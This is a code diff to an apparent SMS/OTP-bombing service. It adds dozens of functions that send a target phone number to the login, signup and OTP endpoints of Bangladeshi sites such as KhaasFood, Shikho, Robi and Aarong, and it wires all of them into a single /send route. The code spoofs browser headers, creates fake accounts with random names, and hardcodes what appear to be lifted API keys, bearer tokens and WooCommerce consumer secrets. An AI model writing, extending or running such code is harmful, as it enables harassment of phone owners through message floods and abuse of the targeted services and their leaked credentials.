@@ -108,6 +108,58 @@ async function hitApi2(phone) {
   return { api: "api2_khaasfood", step1, step2 };
 }
 
+// KhaasFood (api2_2 variant)
+async function hitApi2_2(phone) {
+  const url = "https://www.khaasfood.com/wp-admin/admin-ajax.php";
+  const csrf = "9d9d08e6e5";
+  const headers1 = {
+    accept: "application/json, text/javascript, */*; q=0.01",
+    "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
+    origin: "https://www.khaasfood.com",
+    referer: "https://www.khaasfood.com/",
+    "x-requested-with": "XMLHttpRequest",
+    "user-agent": "Mozilla/5.0",
+  };
+  const headers2 = {
+    accept: "*/*",
+    origin: "https://www.khaasfood.com",
+    referer: "https://www.khaasfood.com/",
+    "x-requested-with": "XMLHttpRequest",
+    "user-agent": "Mozilla/5.0",
+  };
+
+  const data1 = new URLSearchParams({
+    mobileNo: phone,
+    countrycode: "+880",
+    csrf,
+    login: "1",
+    json: "1",
+    action: "digits_check_mob",
+  });
+
+  const postData2 = {
+    mobileNo: phone,
+    digits_reg_mail: phone,
+    dig_nounce: csrf,
+    action: "digits_check_mob",
+    login: "2",
+    countrycode: "+880",
+    digregcode: "+880",
+    digregcode2: "+880",
+    digits: "1",
+    dtype: "2",
+    json: "1",
+    csrf,
+  };
+
+  const [step1, step2] = await Promise.all([
+    safeRequest("api2_2_khaasfood_step1", { method: "POST", url, data: data1, headers: headers1 }),
+    safeRequest("api2_2_khaasfood_step2", { method: "POST", url, data: postData2, headers: headers2 }),
+  ]);
+
+  return { api: "api2_2_khaasfood", step1, step2 };
+}
+
 // Bioscope
 async function hitApi3(phone) {
   return safeRequest("api3_bioscope", {
@@ -138,6 +190,29 @@ async function hitApi4(phone) {
   });
 }
 
+// Bikroy (api4_2 variant with full headers)
+async function hitApi4_2(phone) {
+  return safeRequest("api4_2_bikroy", {
+    method: "GET",
+    url: `https://bikroy.com/data/phone_number_login/verifications/phone_login?phone=${encodeURIComponent(phone)}`,
+    headers: {
+      accept: "application/json, text/plain, */*",
+      "accept-language": "en",
+      "application-name": "web",
+      priority: "u=1, i",
+      referer: "https://bikroy.com/en?login-modal=true&redirect-url=/en",
+      "sec-ch-ua": '"Chromium";v="124", "Google Chrome";v="124", "Not-A.Brand";v="99"',
+      "sec-ch-ua-mobile": "?0",
+      "sec-ch-ua-platform": '"Windows"',
+      "sec-fetch-dest": "empty",
+      "sec-fetch-mode": "cors",
+      "sec-fetch-site": "same-origin",
+      "user-agent":
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+    },
+  });
+}
+
 // Proiojon
 async function hitApi5(phone) {
   return safeRequest("api5_proiojon", {
@@ -161,6 +236,21 @@ async function hitApi5(phone) {
   });
 }
 
+// BeautyBooth (api6)
+async function hitApi6(phone) {
+  return safeRequest("api6_beautybooth", {
+    method: "POST",
+    url: "https://admin.beautybooth.com.bd/api/v2/auth/signup",
+    data: { phone },
+    headers: {
+      "User-Agent": "Dart/2.19 (dart:io)",
+      Accept: "application/json",
+      "Accept-Encoding": "gzip",
+      "Content-Type": "application/json; charset=utf-8",
+    },
+  });
+}
+
 // Medha
 async function hitApi7(phone) {
   return safeRequest("api7_medha", {
@@ -171,6 +261,34 @@ async function hitApi7(phone) {
       "User-Agent": "Dart/3.2 (dart:io)",
       "content-type": "application/json; charset=utf-8",
       authorization: "Bearer",
+    },
+  });
+}
+
+// DeeptoPlay (api8)
+async function hitApi8(phone) {
+  return safeRequest("api8_deeptoplay", {
+    method: "POST",
+    url: "https://api.deeptoplay.com/v2/auth/login?country=BD&platform=web&language=en",
+    data: { number: `+88${phone}` },
+    headers: {
+      accept: "application/json",
+      "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+      authorization: "",
+      "cache-control": "no-cache",
+      "content-type": "application/json",
+      origin: "https://www.deeptoplay.com",
+      pragma: "no-cache",
+      priority: "u=1, i",
+      referer: "https://www.deeptoplay.com/",
+      "sec-ch-ua": '"Google Chrome";v="143", "Chromium";v="143", "Not A(Brand";v="24"',
+      "sec-ch-ua-mobile": "?0",
+      "sec-ch-ua-platform": '"Windows"',
+      "sec-fetch-dest": "empty",
+      "sec-fetch-mode": "cors",
+      "sec-fetch-site": "same-site",
+      "user-agent":
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
     },
   });
 }
@@ -267,6 +385,31 @@ async function hitApi15(phone) {
   return { api: "api15_sheba", token_step: tokenStep, otp_step: otpStep };
 }
 
+// Shikho (api19)
+async function hitApi19(phone) {
+  return safeRequest("api19_shikho", {
+    method: "POST",
+    url: "https://api.shikho.com/auth/v2/send/sms",
+    data: {
+      phone,
+      type: "student",
+      auth_type: "signup",
+      vendor: "shikho",
+    },
+    headers: {
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/109.0",
+      Accept: "application/json, text/plain, */*",
+      "Accept-Language": "en-US,en;q=0.5",
+      "Content-Type": "application/json",
+      Origin: "https://app.shikho.com",
+      Referer: "https://app.shikho.com/",
+      "Sec-Fetch-Dest": "empty",
+      "Sec-Fetch-Mode": "cors",
+      "Sec-Fetch-Site": "same-site",
+    },
+  });
+}
+
 // Circle Reseller
 async function hitApi20(phone) {
   return safeRequest("api20_circle", {
@@ -286,12 +429,128 @@ async function hitApi20(phone) {
   });
 }
 
+// BDTickets (api21)
+async function hitApi21(phone) {
+  return safeRequest("api21_bdtickets", {
+    method: "POST",
+    url: "https://api.bdtickets.com:20100/v1/auth",
+    data: {
+      createUserCheck: true,
+      phoneNumber: `+88${phone}`,
+      applicationChannel: "WEB_APP",
+    },
+    headers: {
+      accept: "application/json, text/plain, */*",
+      "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+      "cache-control": "no-cache",
+      "content-type": "application/json",
+      origin: "https://bdtickets.com",
+      pragma: "no-cache",
+      priority: "u=1, i",
+      referer: "https://bdtickets.com/",
+      "sec-ch-ua": '"Google Chrome";v="143", "Chromium";v="143", "Not A(Brand";v="24"',
+      "sec-ch-ua-mobile": "?0",
+      "sec-ch-ua-platform": '"Windows"',
+      "sec-fetch-dest": "empty",
+      "sec-fetch-mode": "cors",
+      "sec-fetch-site": "same-site",
+      "user-agent":
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+    },
+  });
+}
+
+// RFL Best Buy (api23)
+async function hitApi23(phone) {
+  return safeRequest("api23_rflbestbuy", {
+    method: "POST",
+    url: "https://rflbestbuy.com/api/login/?lang_code=en&currency_code=BDT",
+    data: {
+      company_id: "26",
+      password2: "Riyaz@123",
+      currency_code: "BDT",
+      user_type: "C",
+      email: `${phone}@gmail.com`,
+      g_id: "",
+      lang_code: "en",
+      operating_system: "Android",
+      otp_verify: false,
+      password1: "Riyaz@123",
+      phone,
+      storefront_id: "3",
+    },
+    headers: {
+      Authorization:
+        "Bearer bWlzNTdAcHJhbmdyb3VwLmNvbTpJWE94N1NVUFYwYUE0Rjg4Nmg4bno5V2I2STUzNTNBQQ==",
+      "Content-Type": "application/json",
+      "Accept-Encoding": "gzip",
+      "User-Agent": "okhttp/4.2.2",
+    },
+  });
+}
+
+// Chorki (api24)
+async function hitApi24(phone) {
+  return safeRequest("api24_chorki", {
+    method: "POST",
+    url: "https://api-dynamic.chorki.com/v1/auth/login?country=BD&platform=mobile",
+    data: { number: phone },
+    headers: {
+      "User-Agent": "Chorki/2.0.33 (Android 13; GM1917; GM1917; arm64-v8a)",
+      Accept: "application/json",
+      "Content-Type": "application/json",
+    },
+  });
+}
+
+// HishabExpress (api25)
+async function hitApi25(phone) {
+  const formData = new URLSearchParams({
+    msisdn: phone,
+    hash: "Hello",
+  });
+  return safeRequest("api25_hishabexpress", {
+    method: "POST",
+    url: "https://api.hishabexpress.com/login/status",
+    data: formData,
+    headers: {
+      "user-agent": "Dart/2.19 (dart:io)",
+      "Content-Type": "application/x-www-form-urlencoded",
+    },
+  });
+}
+
 // Chorcha
 async function hitApi26(phone) {
   return safeRequest("api26_chorcha", {
     method: "GET",
     url: `https://mujib.chorcha.net/auth/check?phone=${encodeURIComponent(phone)}`,
     headers: { accept: "*/*", "x-chorcha-mode": "prod", "x-chorcha-platform": "web" },
+  });
+}
+
+// Wafilife (api27)
+async function hitApi27(phone) {
+  return safeRequest("api27_wafilife", {
+    method: "GET",
+    url: `https://m-backend.wafilife.com/wp-json/wc/v2/send-otp?p=${encodeURIComponent(phone)}&consumer_key=ck_e8c5b4a69729dd913dce8be03d7878531f6511ff&consumer_secret=cs_f866e5c6543065daa272504c2eea71044579cff3`,
+  });
+}
+
+// Robi Account Register OTP (api28)
+async function hitApi28(phone) {
+  return safeRequest("api28_robi_register", {
+    method: "POST",
+    url: "https://webapi.robi.com.bd/v1/account/register/otp",
+    data: { phone_number: phone },
+    headers: {
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/109.0",
+      "X-CSRF-TOKEN":
+        "eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJqdGkiOiJnaGd4eGM5NzZoaiIsImlhdCI6MTY4MTQ3MjU5NiwibmJmIjoxNjgxNDcyNTk2LCJleHAiOjE2ODE0NzYxOTYsInVpZCI6IjU3OGpmZkBoZ2hoaiIsInN1YiI6IlJvYmlXZWJTaXRlVjIifQ.-k1ByaD69rmEy1NXzEIT08fJvZ9c6OysjmaQfe8hEz0",
+      Authorization:
+        "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJqdGkiOiJnaGd4eGM5NzZoaiIsImlhdCI6MTY4MTQ3MjU5NiwibmJmIjoxNjgxNDcyNTk2LCJleHAiOjE2ODE0NzYxOTYsInVpZCI6IjU3OGpmZkBoZ2hoaiIsInN1YiI6IlJvYmlXZWJTaXRlVjIifQ.-k1ByaD69rmEy1NXzEIT08fJvZ9c6OysjmaQfe8hEz0",
+      "Content-Type": "application/json",
+    },
   });
 }
 
@@ -553,6 +812,72 @@ async function hitApi53(phone) {
   });
 }
 
+// Eonbazar (api54)
+async function hitApi54(phone) {
+  const randName = randomAlpha(8).toLowerCase();
+  const capName = randName.charAt(0).toUpperCase() + randName.slice(1);
+  const email = `${randomAlpha(10)}${Math.floor(1000 + Math.random() * 9000)}@gmail.com`;
+  const trimMobile = phone.replace(/^0+/, "");
+
+  const [registerStep, loginOtpStep] = await Promise.all([
+    safeRequest("api54_eonbazar_register", {
+      method: "POST",
+      url: "https://app.eonbazar.com/api/auth/register",
+      data: {
+        mobile: phone,
+        name: capName,
+        password: "Soji12345",
+        email,
+      },
+      headers: {
+        "User-Agent":
+          "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
+        "Content-Type": "application/json",
+        carttoken: "5d7bcfdb-27ae-453f-a4b9-6cf94da73032",
+        ordersource: "web",
+        origin: "https://eonbazar.com",
+        referer: "https://eonbazar.com/",
+        "sec-ch-ua": '"Chromium";v="122", "Not(A:Brand";v="24", "Google Chrome";v="122"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "sec-fetch-dest": "empty",
+        "sec-fetch-mode": "cors",
+        "sec-fetch-site": "same-site",
+        "x-requested-with": "XMLHttpRequest",
+      },
+    }),
+    safeRequest("api54_eonbazar_login_otp", {
+      method: "POST",
+      url: "https://app.eonbazar.com/api/auth/login",
+      data: {
+        method: "otp",
+        mobile: trimMobile,
+      },
+      headers: {
+        accept: "*/*",
+        "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+        "cache-control": "no-cache",
+        carttoken: "6c2f5732-65f7-461d-be7e-5dc887af6d37",
+        "content-type": "application/json",
+        origin: "https://eonbazar.com",
+        pragma: "no-cache",
+        priority: "u=1, i",
+        referer: "https://eonbazar.com/",
+        "sec-ch-ua": '"Google Chrome";v="143", "Chromium";v="143", "Not A(Brand";v="24"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "sec-fetch-dest": "empty",
+        "sec-fetch-mode": "cors",
+        "sec-fetch-site": "same-site",
+        "user-agent":
+          "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+      },
+    }),
+  ]);
+
+  return { api: "api54_eonbazar", register_step: registerStep, login_otp_step: loginOtpStep };
+}
+
 // Eat-Z
 async function hitApi55(phone) {
   return safeRequest("api55_eatz", {
@@ -637,6 +962,21 @@ async function hitApi59(phone) {
   });
 }
 
+// Quizgiri (api60)
+async function hitApi60(phone) {
+  return safeRequest("api60_quizgiri", {
+    method: "POST",
+    url: "https://developer.quizgiri.xyz:443/api/v2.0/send-otp",
+    data: {
+      phone,
+      country_code: "+880",
+    },
+    headers: {
+      "Content-Type": "application/json",
+    },
+  });
+}
+
 // MyBL
 async function hitApi61(phone) {
   return safeRequest("api61_mybl", {
@@ -644,6 +984,30 @@ async function hitApi61(phone) {
     url: "https://myblapi.banglalink.net/api/v1/send-otp",
     data: { phone },
     headers: { "Content-Type": "application/json" },
+  });
+}
+
+// Walton Plaza (api62)
+async function hitApi62(phone) {
+  return safeRequest("api62_waltonplaza", {
+    method: "POST",
+    url: "https://api.waltonplaza.com.bd/graphql",
+    data: {
+      operationName: "createCustomerOtp",
+      variables: {
+        auth: {
+          countryCode: "880",
+          deviceUuid: "998283c0-622a-11ee-84c0-190466a47baa",
+          phone,
+        },
+        device: null,
+      },
+      query:
+        "mutation createCustomerOtp($auth: CustomerAuthInput!, $device: DeviceInput) { createCustomerOtp(auth: $auth, device: $device) { message result { id __typename } statusCode __typename } }",
+    },
+    headers: {
+      "Content-Type": "application/json",
+    },
   });
 }
 
@@ -663,6 +1027,77 @@ async function hitApi63(phone) {
   });
 }
 
+// Aarong (api64)
+async function hitApi64(phone) {
+  const url = "https://mcprod.aarong.com/graphql";
+  const headers = {
+    accept: "application/json",
+    "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+    "cache-control": "no-cache",
+    "content-type": "application/json",
+    origin: "https://www.aarong.com",
+    pragma: "no-cache",
+    priority: "u=1, i",
+    referer: "https://www.aarong.com/",
+    "sec-ch-ua": '"Google Chrome";v="143", "Chromium";v="143", "Not A(Brand";v="24"',
+    "sec-ch-ua-mobile": "?0",
+    "sec-ch-ua-platform": '"Windows"',
+    "sec-fetch-dest": "empty",
+    "sec-fetch-mode": "cors",
+    "sec-fetch-site": "same-site",
+    store: "default",
+    "user-agent":
+      "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+  };
+
+  const [checkCustomerExist, generateCustomerToken, resendOtp] = await Promise.all([
+    safeRequest("api64_aarong_check_customer", {
+      method: "POST",
+      url,
+      headers,
+      data: {
+        query: `query{ checkCustomerExist( mobile_number:"${phone}" email:"" ){ status message } }`,
+      },
+    }),
+    safeRequest("api64_aarong_generate_token", {
+      method: "POST",
+      url,
+      headers,
+      data: {
+        query:
+          "mutation generateCustomerToken($email: String!, $password: String!, $type: String!, $mobile_number: String!) { generateCustomerToken( email: $email password: $password type: $type mobile_number: $mobile_number ) { token message } }",
+        variables: {
+          email: "",
+          password: "",
+          type: "mobile_number",
+          mobile_number: phone,
+        },
+      },
+    }),
+    safeRequest("api64_aarong_resend_otp", {
+      method: "POST",
+      url,
+      headers,
+      data: {
+        query:
+          "mutation resendOtp($email: String, $mobile_number: String!, $type: String!) { resendOtp( input: { email: $email mobile_number: $mobile_number type: $type } ) }",
+        variables: {
+          email: "",
+          mobile_number: phone,
+          type: "mobile_number",
+        },
+      },
+    }),
+  ]);
+
+  return {
+    api: "api64_aarong",
+    check_customer_exist: checkCustomerExist,
+    generate_customer_token: generateCustomerToken,
+    resend_otp: resendOtp,
+  };
+}
+
 // Arogga (App)
 async function hitApi65(phone) {
   const formData = new URLSearchParams({
@@ -678,6 +1113,31 @@ async function hitApi65(phone) {
     headers: {
       "User-Agent": "okhttp/4.9.2",
       "Content-Type": "application/x-www-form-urlencoded",
+    },
+  });
+}
+
+// Sundarban Courier (api66)
+async function hitApi66(phone) {
+  return safeRequest("api66_sundarban_courier", {
+    method: "POST",
+    url: "https://api-gateway.sundarbancourierltd.com/graphql",
+    data: {
+      operationName: "CreateAccessToken",
+      variables: {
+        accessTokenFilter: {
+          userName: phone,
+        },
+      },
+      query:
+        "mutation CreateAccessToken($accessTokenFilter: AccessTokenInput!) { createAccessToken(accessTokenFilter: $accessTokenFilter) { message statusCode result { phone otpCounter __typename } __typename } }",
+    },
+    headers: {
+      "Content-Type": "application/json",
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0)",
+      "Accept-Language": "en-US,en;q=0.5",
+      Referer: "https://customer.sundarbancourierltd.com/",
+      Origin: "https://customer.sundarbancourierltd.com",
     },
   });
 }
@@ -748,11 +1208,14 @@ async function hitApi72(phone) {
 }
 
 const handlers = [
-  hitApi1, hitApi2, hitApi3, hitApi4, hitApi5, hitApi7, hitApi9, hitApi10,
-  hitApi11, hitApi12, hitApi15, hitApi20, hitApi26, hitApi29, hitApi31, hitApi32,
-  hitApi32_2, hitApi33, hitApi35, hitApi35_2, hitApi36, hitApi37, hitApi41, hitApi43,
-  hitApi46, hitApi49, hitApi52, hitApi53, hitApi55, hitApi56, hitApi56_2, hitApi57,
-  hitApi58, hitApi59, hitApi61, hitApi63, hitApi65, hitApi71, hitApi72,
+  hitApi1, hitApi2, hitApi2_2, hitApi3, hitApi4, hitApi4_2, hitApi5, hitApi6,
+  hitApi7, hitApi8, hitApi9, hitApi10, hitApi11, hitApi12, hitApi15, hitApi19,
+  hitApi20, hitApi21, hitApi23, hitApi24, hitApi25, hitApi26, hitApi27, hitApi28,
+  hitApi29, hitApi31, hitApi32, hitApi32_2, hitApi33, hitApi35, hitApi35_2,
+  hitApi36, hitApi37, hitApi41, hitApi43, hitApi46, hitApi49, hitApi52, hitApi53,
+  hitApi54, hitApi55, hitApi56, hitApi56_2, hitApi57, hitApi58, hitApi59,
+  hitApi60, hitApi61, hitApi62, hitApi63, hitApi64, hitApi65, hitApi66,
+  hitApi71, hitApi72,
 ];
 
 app.get(["/", "/send"], async (req, res) => {
